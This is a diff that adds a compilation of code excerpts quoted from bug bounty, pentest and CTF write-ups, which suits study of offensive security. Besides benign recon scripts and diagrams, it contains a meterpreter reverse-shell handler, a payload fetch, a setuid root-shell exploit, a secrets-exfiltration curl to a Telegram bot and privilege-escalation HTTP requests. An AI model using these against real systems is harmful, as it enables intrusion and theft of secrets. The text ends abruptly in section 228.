@@ -2898,3 +2898,1947 @@ fastify.listen({ port: 3002 }).then(() => {
   console.error('tmpdir', require('os').tmpdir())
 })
 ```
+
+## 172. Shodan Beyond Dorks
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+ips = [l.strip() for l in open("ips.txt") if l.strip()]
+alert = api.create_alert("target-watch", ips)
+print("Alert ID:", alert["id"])
+```
+
+## 173. Build your own bug bounty recon tool
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+#!/bin/bash
+PATH_TO_DIRSEARCH="/Users/yourname/tools/dirsearch"
+DOMAIN=$1
+DIRECTORY=${DOMAIN}_recon
+echo "Creating directory $DIRECTORY."
+mkdir $DIRECTORY
+nmap $DOMAIN > $DIRECTORY/nmap
+echo "The results of nmap scan are stored in $DIRECTORY/nmap."
+$PATH_TO_DIRSEARCH/dirsearch.py -u $DOMAIN -e php --simple-report=$DIRECTORY/dirsearch
+echo "The results of dirsearch scan are stored in $DIRECTORY/dirsearch."
+```
+
+## 174. Build your own bug bounty recon tool
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+#!/bin/bash
+PATH_TO_DIRSEARCH="/Users/yourname/tools/dirsearch"
+TODAY=$(date)
+echo "This scan was created on $TODAY"
+DOMAIN=$1
+DIRECTORY=${DOMAIN}_recon
+echo "Creating directory $DIRECTORY."
+mkdir $DIRECTORY
+nmap $DOMAIN > $DIRECTORY/nmap
+echo "The results of nmap scan are stored in $DIRECTORY/nmap."
+$PATH_TO_DIRSEARCH/dirsearch.py -u $DOMAIN -e php --simple-report=$DIRECTORY/dirsearch
+echo "The results of dirsearch scan are stored in $DIRECTORY/dirsearch."
+```
+
+## 175. Build your own bug bounty recon tool
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+#!/bin/bash
+PATH_TO_DIRSEARCH="/Users/yourname/tools/dirsearch"
+TODAY=$(date)
+echo "This scan was created on $TODAY"
+DOMAIN=$1
+DIRECTORY=${DOMAIN}_recon
+echo "Creating directory $DIRECTORY."
+mkdir $DIRECTORY 
+if [ "$2" == "nmap-only" ]; then
+  nmap $DOMAIN > $DIRECTORY/nmap
+  echo "The results of nmap scan are stored in $DIRECTORY/nmap."
+elif [ "$2" == "dirsearch-only" ]; then  
+  $PATH_TO_DIRSEARCH/dirsearch.py -u $DOMAIN -e php --simple-report=$DIRECTORY/dirsearch
+  echo "The results of dirsearch scan are stored in $DIRECTORY/dirsearch."
+else
+  nmap $DOMAIN > $DIRECTORY/nmap
+  echo "The results of nmap scan are stored in $DIRECTORY/nmap."
+  $PATH_TO_DIRSEARCH/dirsearch.py -u $DOMAIN -e php --simple-report=$DIRECTORY/dirsearch
+  echo "The results of dirsearch scan are stored in $DIRECTORY/dirsearch."
+fi
+```
+
+## 176. Build your own bug bounty recon tool
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+#!/bin/bash
+PATH_TO_DIRSEARCH="/Users/yourname/tools/dirsearch"
+TODAY=$(date)
+echo "This scan was created on $TODAY"
+DOMAIN=$1
+DIRECTORY=${DOMAIN}_recon
+echo "Creating directory $DIRECTORY."
+mkdir $DIRECTORY
+case $2 in
+  nmap-only)
+    nmap $DOMAIN > $DIRECTORY/nmap
+    echo "The results of nmap scan are stored in $DIRECTORY/nmap."
+    ;;
+  dirsearch-only)
+    $PATH_TO_DIRSEARCH/dirsearch.py -u $DOMAIN -e php --simple-report=$DIRECTORY/dirsearch
+    echo "The results of dirsearch scan are stored in $DIRECTORY/dirsearch."
+    ;;         
+  crt-only)       
+    curl "https://crt.sh/?q=$DOMAIN&output=json" -o $DIRECTORY/crt
+    echo "The results of cert parsing is stored in $DIRECTORY/crt."
+    ;;
+  *)
+    nmap $DOMAIN > $DIRECTORY/nmap
+    echo "The results of nmap scan are stored in $DIRECTORY/nmap."
+    $PATH_TO_DIRSEARCH/dirsearch.py -u $DOMAIN -e php --simple-report=$DIRECTORY/dirsearch
+    echo "The results of dirsearch scan are stored in $DIRECTORY/dirsearch."
+    curl "https://crt.sh/?q=$DOMAIN&output=json" -o $DIRECTORY/crt
+    echo "The results of cert parsing is stored in $DIRECTORY/crt."
+    ;;
+esac
+```
+
+## 177. Build your own bug bounty recon tool
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+#!/bin/bash
+PATH_TO_DIRSEARCH="/Users/yourname/tools/dirsearch"
+TODAY=$(date)
+echo "This scan was created on $TODAY"
+DOMAIN=$1
+DIRECTORY=${DOMAIN}_recon
+echo "Creating directory $DIRECTORY."
+mkdir $DIRECTORY
+nmap_scan() {
+  nmap $DOMAIN > $DIRECTORY/nmap
+  echo "The results of nmap scan are stored in $DIRECTORY/nmap."
+}
+dirsearch_scan() {
+  $PATH_TO_DIRSEARCH/dirsearch.py -u $DOMAIN -e php --simple-report=$DIRECTORY/dirsearch
+  echo "The results of dirsearch scan are stored in $DIRECTORY/dirsearch."
+}
+crt_scan() {
+  curl "https://crt.sh/?q=$DOMAIN&output=json" -o $DIRECTORY/crt
+  echo "The results of cert parsing is stored in $DIRECTORY/crt."
+}
+case $2 in
+  nmap-only)
+    nmap_scan
+    ;;
+  dirsearch-only)
+    dirsearch_scan
+    ;;         
+  crt-only)       
+    crt_scan
+    ;;
+  *)
+    nmap_scan
+    dirsearch_scan
+    crt_scan
+    ;;     
+esac
+```
+
+## 178. Build your own bug bounty recon tool
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+for DOMAIN in "${@:$OPTIND:$#}"; do
+  DIRECTORY=${DOMAIN}_recon
+  echo "Creating directory $DIRECTORY."
+  mkdir $DIRECTORY
+  # call your scan functions here based on $MODE
+done
+```
+
+## 179. Build your own bug bounty recon tool
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+#!/bin/bash
+PATH_TO_DIRSEARCH="/Users/yourname/tools/dirsearch"
+nmap_scan() {
+  nmap $DOMAIN > $DIRECTORY/nmap
+  echo "The results of nmap scan are stored in $DIRECTORY/nmap."
+}
+dirsearch_scan() {
+  $PATH_TO_DIRSEARCH/dirsearch.py -u $DOMAIN -e php --simple-report=$DIRECTORY/dirsearch
+  echo "The results of dirsearch scan are stored in $DIRECTORY/dirsearch."
+}
+crt_scan() {
+  curl "https://crt.sh/?q=$DOMAIN&output=json" -o $DIRECTORY/crt
+  echo "The results of cert parsing is stored in $DIRECTORY/crt."
+}
+getopts "m:" OPTION
+MODE=$OPTARG
+for DOMAIN in "${@:$OPTIND:$#}"; do
+  DIRECTORY=${DOMAIN}_recon
+  echo "Creating directory $DIRECTORY."
+  mkdir $DIRECTORY
+  case $MODE in
+    nmap-only)
+      nmap_scan
+      ;;
+    dirsearch-only)
+      dirsearch_scan
+      ;;
+    crt-only)
+      crt_scan
+      ;;
+    *)
+      nmap_scan
+      dirsearch_scan
+      crt_scan
+      ;;
+  esac
+  echo "Generating recon report for $DOMAIN..."
+  TODAY=$(date)
+  echo "This scan was created on $TODAY" > $DIRECTORY/report
+  if [ -f $DIRECTORY/nmap ]; then
+    echo "Results for Nmap:" >> $DIRECTORY/report
+    grep -E "^\s*\S+\s+\S+\s+\S+\s*$" $DIRECTORY/nmap >> $DIRECTORY/report
+  fi
+  if [ -f $DIRECTORY/dirsearch ]; then
+    echo "Results for Dirsearch:" >> $DIRECTORY/report
+    cat $DIRECTORY/dirsearch >> $DIRECTORY/report
+  fi
+  if [ -f $DIRECTORY/crt ]; then
+    echo "Results for crt.sh:" >> $DIRECTORY/report
+    jq -r ".[] | .name_value" $DIRECTORY/crt >> $DIRECTORY/report
+  fi
+done
+```
+
+## 180. Build your own bug bounty recon tool
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+#!/bin/bash
+nmap_scan() {
+  nmap $DOMAIN > $DIRECTORY/nmap
+  echo "The results of nmap scan are stored in $DIRECTORY/nmap."
+}
+dirsearch_scan() {
+  $PATH_TO_DIRSEARCH/dirsearch.py -u $DOMAIN -e php --simple-report=$DIRECTORY/dirsearch
+  echo "The results of dirsearch scan are stored in $DIRECTORY/dirsearch."
+}
+crt_scan() {
+  curl "https://crt.sh/?q=$DOMAIN&output=json" -o $DIRECTORY/crt
+  echo "The results of cert parsing is stored in $DIRECTORY/crt."
+}
+```
+
+## 181. Build your own bug bounty recon tool
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+while getopts "m:i" OPTION; do
+  case $OPTION in
+    m)
+      MODE=$OPTARG
+      ;;
+    i)
+      INTERACTIVE=true
+      ;;
+  esac
+done
+scan_domain() {
+  DOMAIN=$1
+  DIRECTORY=${DOMAIN}_recon
+  echo "Creating directory $DIRECTORY."
+  mkdir $DIRECTORY
+  case $MODE in
+    nmap-only)
+      nmap_scan
+      ;;
+    dirsearch-only)
+      dirsearch_scan
+      ;;
+    crt-only)
+      crt_scan
+      ;;
+    *)
+      nmap_scan
+      dirsearch_scan
+      crt_scan
+      ;;
+  esac
+}
+report_domain() {
+  DOMAIN=$1
+  DIRECTORY=${DOMAIN}_recon
+  echo "Generating recon report for $DOMAIN..."
+  TODAY=$(date)
+  echo "This scan was created on $TODAY" > $DIRECTORY/report
+  if [ -f $DIRECTORY/nmap ]; then
+    echo "Results for Nmap:" >> $DIRECTORY/report
+    grep -E "^\s*\S+\s+\S+\s+\S+\s*$" $DIRECTORY/nmap >> $DIRECTORY/report
+  fi
+  if [ -f $DIRECTORY/dirsearch ]; then
+    echo "Results for Dirsearch:" >> $DIRECTORY/report
+    cat $DIRECTORY/dirsearch >> $DIRECTORY/report
+  fi
+  if [ -f $DIRECTORY/crt ]; then
+    echo "Results for crt.sh:" >> $DIRECTORY/report
+    jq -r ".[] | .name_value" $DIRECTORY/crt >> $DIRECTORY/report
+  fi
+}
+if [ "$INTERACTIVE" ]; then
+  INPUT=""
+  while [ "$INPUT" != "quit" ]; do
+    echo "Please enter a domain (or type 'quit' to exit):"
+    read INPUT
+    if [ "$INPUT" != "quit" ]; then
+      scan_domain "$INPUT"
+      report_domain "$INPUT"
+    fi
+  done
+else
+  # process domains from command line as before
+fi
+```
+
+## 182. Hacking at Scale
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import sys
+import uuid
+import logging
+from celery.result import AsyncResult
+from tasks import app, execute_command
+# Set up logging
+logging.basicConfig(level=logging.INFO, filename='/tmp/scheduler.log')
+logger = logging.getLogger(__name__)
+def main():
+    logger.info("Starting scheduler")
+    run_id = str(uuid.uuid4())
+    print(f"Started DistShell run {run_id}. Waiting for results...")
+    # Read commands
+    if len(sys.argv) > 1:
+        commands = [' '.join(sys.argv[1:])]
+    else:
+        commands = []
+        current_command = []
+        for line in sys.stdin:
+            line = line.strip()
+            if line:
+                current_command.append(line)
+            elif current_command:
+                commands.append(' '.join(current_command))
+                current_command = []
+        if current_command:
+            commands.append(' '.join(current_command))
+    # Queue tasks with round-robin routing
+    task_results = []
+    queues = ['queue1', 'queue2', 'queue3']
+    for i, cmd in enumerate(commands):
+        queue = queues[i % len(queues)]
+        logger.info(f"Queuing command '{cmd}' to {queue}")
+        result = execute_command.apply_async(args=[cmd, run_id], queue=queue)
+        task_results.append((result, cmd))
+    # Collect results
+    completed = 0
+    total = len(task_results)
+    while completed < total:
+        for result, cmd in task_results:
+            if result.ready():
+                if result.successful():
+                    res = result.get()
+                    print(f"Result from {res['worker']} (Command: {cmd}):")
+                    print(res['output'])
+                    logger.info(f"Received result for '{cmd}' from {res['worker']}: {res['output']}")
+                else:
+                    print(f"Error for command '{cmd}': Task failed")
+                    logger.error(f"Task failed for command '{cmd}'")
+                completed += 1
+                task_results.remove((result, cmd))
+        import time
+        time.sleep(1)
+    print("All commands processed.")
+    logger.info("All commands processed")
+if __name__ == "__main__":
+    main()
+```
+
+## 183. My First Bug Bounty Story
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -X POST https://opt-mainnet.g.alchemy.com/v2/[redacted-api-key1] \
+  -H "Content-Type: application/json" \
+  -d '{"jsonrpc":"2.0","id":1,"method":"eth_blockNumber","params":[]}'
+```
+
+## 184. Easy Custom Headers For Your Bug Bounty Tooling
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+# Custom headers for HackerOne
+alias ffuf='ffuf -H "X-Hackerone: t3ngu42"'
+alias httpx='httpx -H "X-Hackerone: t3ngu42"'
+alias nuclei='nuclei -H "X-Hackerone: t3ngu42"'
+alias sqlmap='sqlmap --headers="X-Hackerone: t3ngu42"'
+alias curl='curl -H "X-Hackerone: t3ngu42"'
+alias wpscan='wpscan --headers "X-hackerone: t3ngu42" --random-user-agent --api-token [redacted]'
+```
+
+## 185. FullMounty (Easy) PwnTillDawn Walkthrough.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+#In your machine where the payload located
+python3 -m http.server 8888
+```
+
+## 186. FullMounty (Easy) PwnTillDawn Walkthrough.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+#In the vulnerable machine 
+wget http:/<YOUR-VPN-IP ADDRESS:8888>/<YOUR PAYLOAD>
+```
+
+## 187. FullMounty (Easy) PwnTillDawn Walkthrough.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+use exploit/multi/handler 
+ setg LHOST <your-vpn-ip-address>
+ set payload linux/x86/meterpreter/reverse_tcp
+ exploit -z
+```
+
+## 188. FullMounty (Easy) PwnTillDawn Walkthrough.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+use exploit/linux/local/rds_rds_page_copy_user_priv_esc
+set session <your-session-number>
+```
+
+## 189. 403 Bypass Techniques for Bug Bounty
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+X-Forwarded-For: 127.0.0.1  
+X-Forwarded-For-Original: 127.0.0.1  
+X-Forwarded-Host: 127.0.0.1
+```
+
+## 190. How I Found My Favorite Bug in a Top Bug Bounty Program
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /api/websites/e13c4199-71c9-4008-9cf9-55faa633c739/messages HTTP/2
+Host: Captinsharky 
+Cookie: 
+{"message":{"role":"user","content":[{"type":"text","text":"bug bounty coures simple "}]},"modelExperimentActive":false}
+```
+
+## 191. How I made $64k from deleted files — a bug bounty story
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -F chat_id="XXXXXXXXXXXXX" \
+     -F document=@"$ORG_NAME.$REPO_NAME.secrets.txt" \
+     -F caption="New secerts - $ORG_NAME - $REPO_NAME" \
+     'https://api.telegram.org/botXXXXXXXXXXXXX:XXXXXXXXXXXXX/sendDocument'
+```
+
+## 192. Master NFS Enumeration with RPCScan & SuperEnum | Ultimate Bug Bounty & Pentesting Guide!
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+cd /mnt/nfs
+echo 'int main() { setuid(0); system("/bin/bash"); }' > exploit.c
+gcc exploit.c -o exploit
+chmod +s exploit
+```
+
+## 193. My First Bug Bounty Success
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+// Client-side validation for the required ID
+const requiredIdRegex = /^R[XYZ]\d{7}$/i;
+if (!requiredIdRegex.test(inputId)) {
+  alert("Invalid required ID");
+}
+```
+
+## 194. My First Bug Bounty Success
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+// Generate a valid required ID (format: R[XYZ] + 7 digits)
+function generateRequiredId() {
+  const prefix = 'R' + ['X', 'Y', 'Z'][Math.floor(Math.random() * 3)];
+  const digits = String(Math.floor(Math.random() * 10000000)).padStart(7, '0');
+  return prefix + digits;
+}
+console.log('Required ID:', generateRequiredId());
+```
+
+## 195. 10 Secrets Every Bug Bounty Hunter Must Know
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+# Example of high-impact vulnerability assessment
+def assess_vulnerability_impact(vulnerability):
+    business_impact = calculate_business_risk()
+    technical_severity = assess_cvss_score()
+    exploitation_complexity = determine_complexity()
+    
+    return (business_impact * 0.5 + 
+            technical_severity * 0.3 + 
+            exploitation_complexity * 0.2)
+```
+
+## 196. http host header attacks in web app penetration testing 2023 19199dc8a577
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /web-security HTTP/1.1
+Host: portswigger.net
+```
+
+## 197. #2 Host Header Injection — Secure Code Explain
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import java.io.IOException;
+import javax.servlet.http.HttpServletRequest;
+import javax.servlet.http.HttpServletResponse;
+public class PasswordResetServlet {
+public void resetPassword(HttpServletRequest request, HttpServletResponse response) throws IOException {
+String email = request.getParameter("email");
+String resetLink = "https://" + request.getHeader("Host") + "/reset-password?email=" + email;
+// Send password reset link to the user's email
+// ...
+response.sendRedirect(resetLink);
+}
+}
+```
+
+## 198. CVE 2022–33082 Practical Exploitation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+# Download the program from the Internet - pick the proper version for your processor:
+# amd64
+curl -L -o opa https://openpolicyagent.org/downloads/v0.41.0/opa_linux_amd64_static
+# arm64
+curl -L -o opa https://openpolicyagent.org/downloads/v0.41.0/opa_linux_arm64_static
+```
+
+## 199. Host Header Injection / Redirect on Spotify — Bounty $200
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /.. HTTP/2
+Host: www.evil.com
+Accept-Encoding: gzip, deflate
+Accept: */*
+Accept-Language: en
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.45 Safari/537.36
+```
+
+## 200. Mass Assignment
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /users/1 HTTO/1.1
+HOST: hacked.com
+Content-Type: application/json
+{
+ "name":"Mike",
+ "email":"mike@twitter.com",
+ "admin":"true"
+}
+```
+
+## 201. Finding CVE-2022–3786 (openssl) with Mayhem
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+#include <sys/types.h>
+#include <sys/stat.h>
+#include <fcntl.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+/* From punycode test. See link below.
+** <https://github.com/openssl/openssl/commit/a0af4a3c8b18c435a5a4afb28b3ad1a2730e6ea8#diff-83399d92c96bb1f4616b5c6f090053b95834cdbc7bb37bb0d835d1555f69e8ad>
+*/
+#include <openssl/crypto.h>
+#include <string.h>
+#include "crypto/punycode.h"
+#include "internal/nelem.h"
+/* This is from crypto/punycode.c
+** Why not the header? I dunno. */
+#define LABEL_BUF_SIZE 512
+int main(int argc, char ** argv){
+    int fd;
+    struct stat stat;
+    int result;
+    /* Ensure we have the correct number of arguments. */
+    if (argc != 2) {
+        fprintf(stderr, "Usage: %s <file>\\n", argv[0]);
+        exit(EXIT_FAILURE);
+    }
+    /* Open the file passed in to argv[1]. */
+    fd = open(argv[1], O_RDONLY);
+    /* Check that the file exists. */
+    if (fd < 0) {
+        perror("Open");
+        return EXIT_FAILURE;
+    }
+    /* Get the size of the file. */
+    if (fstat(fd, &stat) < 0) {
+        perror("fstat");
+        return EXIT_FAILURE;
+    }
+    /* Create a buffer of that size. */
+    char * in = malloc(stat.st_size);
+    /* Read the contents of the file into the buffer at once. */
+    if (read(fd, in, stat.st_size) < 0) {
+        perror("read");
+        return EXIT_FAILURE;
+    }
+    /* If DEBUG is defined, print the contents of the buffer.
+    ** Users can set this at compilation time with -DDEBUG
+    */
+    #ifdef DEBUG
+        printf("The contents of the file: %s", in);
+    #endif
+    /* Call the function we want to test. */
+    char ulabel[256];
+    size_t size = sizeof(ulabel) - 1;
+    memset(ulabel, 0, sizeof(ulabel));
+    result = ossl_a2ulabel(in, ulabel, &size);
+    printf("ossl_a2ulabel returned: %d\\n", result);
+    /* Free the buffer and set it to NULL. */
+    free(in);
+    in = NULL;
+    /* Exit the program. */
+    return result;
+}
+```
+
+## 202. Finding CVE-2022–3786 (openssl) with Mayhem
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+# Specifies the version of Mayhem.
+version: '2.0'
+project: openssl
+# The name of the target you are testing. A single target could have multiple
+# targets.
+target: openssl
+# image
+image: whatthefuzz/openssl-cve-2022-3768:latest
+# Sets the explicit tasks that will be executed for the Mayhem run. The `tasks` parameter can be set to include the following tasks: Exploitability Factors, Behavior Testing, Regression Testing, Coverage Analysis.
+tasks:
+  - name: exploitability_factors
+  - name: regression_testing
+  - name: behavior_testing
+# Defines the location of the seed test suite for Mayhem runs. The `tests` parameter accepts multiple methods for specifying the seed tests location for the current Mayhem run. In addition, when setting a local test suite directive, Mayhem will upload the test suite as a tar file to the Mayhem instance and substitute the Mayhemfile with an updated URL to the uploaded test suite file. If no test suite values are set via the source Mayhemfile, Mayhem will set [default test suite values](#default-values).
+testsuite:
+  - file://input
+# An optional numeric UNIX user id to use as the target uid.
+uid: 0 # Default: derived from ''image''
+# An optional numeric UNIX group id to use as the target gid.
+gid: 0 # Default: derived from ''image''
+# cmds (Required)
+# A list of cmd objects to specify the different ways to test the packaged
+# application.
+cmds:
+  - cmd: /harness/harness @@
+    max_length: 50000000
+    timeout: 5
+   # maximum amount of memory (in MB) to allow the target to allocate.
+    memory_limit: 8192 # Default: automatic
+   # Set to true *only* if the target executable is compiled with a sanitizer
+    sanitizer: false # Default: automatic
+  
+   # Set to true *only* if the target executable is compiled with AFL instrumentation.
+    afl: true # Default: automatic
+```
+
+## 203. I found a secret door into an admin panel — and got paid $1350 for it
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /auth/v1/token?grant_type=password HTTP/1.1
+Host: supabase.co
+Apikey: sb_*****************
+Origin: https://pay.redacted.com
+```
+
+## 204. I found a secret door into an admin panel — and got paid $1350 for it
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -X POST "https://[redacted].supabase.co/auth/v1/signup" \
+  -H "apikey: [key found in traffic]" \
+  -H "Content-Type: application/json" \
+  -d '{"email":"test@example.com","password":"Password123!"}'
+```
+
+## 205. My Autonomous Hunt Harness Found an Origin-Hostname Bypass That Exposed a Non-Public WordPress Site
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Request
+   ↓
+Cloudflare
+   ↓
+301
+   ↓
+Application hidden
+```
+
+## 206. My Autonomous Hunt Harness Found an Origin-Hostname Bypass That Exposed a Non-Public WordPress Site
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Request
+   ↓
+Origin
+   ↓
+WordPress
+```
+
+## 207. My Autonomous Hunt Harness Found a Critical BOLA That Let Any Authenticated User Write to a Shared…
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Authenticated User
+        |
+        v
+Authorized Entity
+        |
+        v
+Requested Object
+```
+
+## 208. My Autonomous Hunt Harness Found a Critical BOLA That Let Any Authenticated User Write to a Shared…
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Normal request
+     |
+     v
+Authorization
+     |
+     v
+User's entity
+```
+
+## 209. My Autonomous Hunt Harness Found a Critical BOLA That Let Any Authenticated User Write to a Shared…
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Requested object
+      |
+      v
+Belongs to
+      |
+      v
+Authenticated user's entity
+```
+
+## 210. My Autonomous Hunt Harness Found a Critical BOLA That Let Any Authenticated User Write to a Shared…
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+current_user
+      |
+      v
+authorized_entity
+      |
+      v
+authorized_folder
+      |
+      v
+requested_object
+```
+
+## 211. My Autonomous Hunt Harness Found a Critical BOLA That Let Any Authenticated User Write to a Shared…
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Authenticated User
+       |
+       v
+Determine authorized entity
+       |
+       v
+Determine authorized folder
+       |
+       v
+Verify requested object belongs to folder
+       |
+       v
+Call SharePoint / Graph
+```
+
+## 212. My Autonomous Hunt Harness Found a Critical BOLA That Let Any Authenticated User Write to a Shared…
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Authenticated user
+        ↓
+Authorized entity
+        ↓
+Requested object
+```
+
+## 213. Bypassing reCAPTCHA Due to Missing Server-Side Validation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /signup
+g-recaptcha-response=<token>
+email=user1@example.com
+```
+
+## 214. Bypassing reCAPTCHA Due to Missing Server-Side Validation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /signup
+g-recaptcha-response=<same_token> //Removed
+email=user2@example.com
+```
+
+## 215. Bypassing reCAPTCHA Due to Missing Server-Side Validation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /signup
+g-recaptcha-response=<same_token> //Removed
+email=user3@example.com
+```
+
+## 216. How I Accidentally Stumbled Into a 225,000-Record Data Leak (And Got Paid For It)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /api/companies?limit=5 HTTP/1.1
+Host: employers.[REDACTED].com
+```
+
+## 217. How I Accidentally Stumbled Into a 225,000-Record Data Leak (And Got Paid For It)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+# What an attacker script might look like (conceptual illustration only)
+import requests, time
+```
+
+## 218. How I Accidentally Stumbled Into a 225,000-Record Data Leak (And Got Paid For It)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Unauthenticated Actor
+        │
+        ▼
+GET /api/companies?limit=101&offset=N
+(No auth required)
+        │
+        ▼
+Receives: EmployerServiceRepId (staff UUIDs)
+          hubspotLink (live CRM URLs)
+          isVIP (premium customer flag)
+          acquiredByTeam (sales territory)
+          verificationTier.userName (employee username)
+        │
+        ├──► Staff Enumeration → Spear phishing internal employees
+        │
+        ├──► CRM Exposure → Competitive intelligence on active deals
+        │
+        ├──► VIP List → Targeted attacks on highest-value accounts
+        │
+        └──► Full DB Dump → 225k records scraped overnight
+```
+
+## 219. Amaterasu | ProvingGrounds | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+┌──(root㉿user)-[/run/…/user/2024/HTBox/amateurasu]
+└─# curl -X POST "http://192.168.170.249:33414/file-upload" \
+     -F "filename=test.txt" \
+     -F "file=@/run/media/user/2024/HTBox/amateurasu/test.txt"\
+{"message":"File successfully uploaded"}
+```
+
+## 220. Amaterasu | ProvingGrounds | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+┌──(root㉿user)-[/run/…/user/2024/HTBox/amateurasu]
+└─# curl -X POST "http://192.168.170.249:33414/file-upload" \
+     -F "filename=/home/alfredo/.ssh/id_rsa.pub" \
+     -F "file=@/run/media/user/2024/HTBox/amateurasu/id_rsa.pub"
+{"message":"Allowed file types are txt, pdf, png, jpg, jpeg, gif"}
+```
+
+## 221. Amaterasu | ProvingGrounds | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+┌──(root㉿user)-[/run/…/user/2024/HTBox/amateurasu]
+└─# curl -X POST "http://192.168.170.249:33414/file-upload" \
+     -F "filename=/home/alfredo/.ssh/authorized_keys" \
+     -F "file=@/run/media/user/2024/HTBox/amateurasu/id_rsa.pub.gif"
+{"message":"File successfully uploaded"}
+```
+
+## 222. I found a secret door into an admin panel — and got paid $750 for it
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /auth/v1/token?grant_type=password HTTP/1.1
+Host: supabase.co
+Apikey: sb_*****************
+Origin: https://pay.redacted.com
+```
+
+## 223. I found a secret door into an admin panel — and got paid $750 for it
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -X POST "https://[redacted].supabase.co/auth/v1/signup" \
+  -H "apikey: [key found in traffic]" \
+  -H "Content-Type: application/json" \
+  -d '{"email":"test@example.com","password":"Password123!"}'
+# What came back:
+{ "role": "authenticated", "email": "test@example.com" }
+# Translation: "Welcome! You're in."
+```
+
+## 224. How a Failed Payment Turned Into a Successful Order
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /api/v2/paymentverify?token=721c2eb6-9e20-4107-a237-5f21...&status=eyJ1bm1hcHBlZFN0YXR1cyI6InVzZXJDYW5jZWxsZWQiLCJsYXN0TmFtZSI6IiIsInBheW1lbnRNb2RlIjoiIiwidWRmNSI6IndlYiIsImRpc2NvdW50IjoiMC4wMCIsImVkIjoiLi4uIiwic2VydmljZVN0YXR1cyI6InN1Y2Nlc3MiLCJzdGF0dXMiOiJmYWlsdXJlIn0=...
+Host: redacted.com
+Referer: https://secure.payment-gateway.example/
+```
+
+## 225. When the Frontend Lies
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /api/hub/api/flows/initialize HTTP/2
+Host: app.example.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:147.0) Gecko/20100101 Firefox/147.0
+Accept: application/json, text/plain, */*
+Content-Type: application/json
+Authorization: Bearer <unprivileged_token>
+Role: <role_id>
+Company: <company_id>
+Requestedaccesslevel: ADMIN
+{
+    "flowId": "standaloneRemovePeople",
+    "target": {
+        "uuid": "standaloneRemovePeople_cd696c3f-ed4a-4c0c-ab18-500130a0a2f6"
+    },
+    "changes": {},
+    "onCompleteRedirectUrl": "",
+    "onSaveAndExitUrl": ""
+}
+```
+
+## 226. When the Frontend Lies
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /api/hub/api/flows/initialize HTTP/2
+Host: app.example.com
+Authorization: Bearer <unprivileged_token>
+Role: <role_id>
+Company: <company_id>
+Content-Type: application/json
+{
+    "flowId": "standaloneAddPeople",
+    "target": {
+        "uuid": "standaloneAddPeople_541393bb-8122-451f-bdd1-6edce370d309"
+    },
+    "changes": {},
+    "onCompleteRedirectUrl": "",
+    "onSaveAndExitUrl": ""
+}
+```
+
+## 227. Use-After-Free in curl’s SMB connection reuse
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+# Build curl with ASAN & SMB
+./configure --with-openssl --enable-smb
+make CFLAGS="-fsanitize=address -g" LDFLAGS="-fsanitize=address"
+```
+
+## 228. Shenzi | Proving Grounds | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+┌──(root㉿user)-[/home/user]
